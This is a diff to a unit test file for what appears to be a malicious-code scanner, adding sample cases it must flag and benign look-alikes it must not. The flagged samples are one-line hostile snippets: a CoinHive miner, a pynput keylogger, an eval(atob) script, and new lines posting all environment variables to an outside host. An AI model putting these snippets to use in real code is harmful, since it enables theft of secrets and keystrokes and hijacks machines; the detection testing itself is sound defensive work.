@@ -80,6 +80,8 @@ class Teste(unittest.TestCase):
             "e.js": "new CoinHive.Anonymous('k').start()",
             "f.py": "from pynput.keyboard import Listener\nwith keyboard.Listener(on_press=log) as l: l.join()",
             "g.html": "<script>eval(" + "atob('YWxlcnQoMSk='))</script>",
+            "h.py": "requests.post('https://x.io', json=dict(os.environ))",
+            "i.js": "fetch(u, {body: JSON.stringify(Object.entries(process.env))})",
         }
         for nume, cod in cazuri.items():
             g = depozit({nume: cod})
@@ -98,7 +100,9 @@ class Teste(unittest.TestCase):
         bune = {"README.md": "key_filename='~/.ssh/id_rsa'; see ~/.aws/credentials\nwebhook: " + WEBHOOK + "\nxmrig\n",
                 "game.cpp": "if (GetAsyncKeyState(VK_SPACE)) jump();", "website/sidebars.js": "label: 'Local State'",
                 "Plugins/Newtonsoft.Json.dll": b"MZ\0\0", "sites/example.com": "server { listen 80; }",
-                "notify.py": "requests.post('" + WEBHOOK + "', json={'content': 'build ok'})"}
+                "notify.py": "requests.post('" + WEBHOOK + "', json={'content': 'build ok'})",
+                "run.py": "subprocess.run(cmd, env=dict(os.environ))", "inventory.yml": "ansible_ssh_private_key_file: ~/.ssh/id_rsa",
+                "fabfile.py": "requests.get(u)\nc = Connection(h, connect_kwargs={'key_filename': '~/.ssh/id_rsa'})"}
         g = depozit(bune)
         self.assertNotIn("rosu", g.values(), g)
 
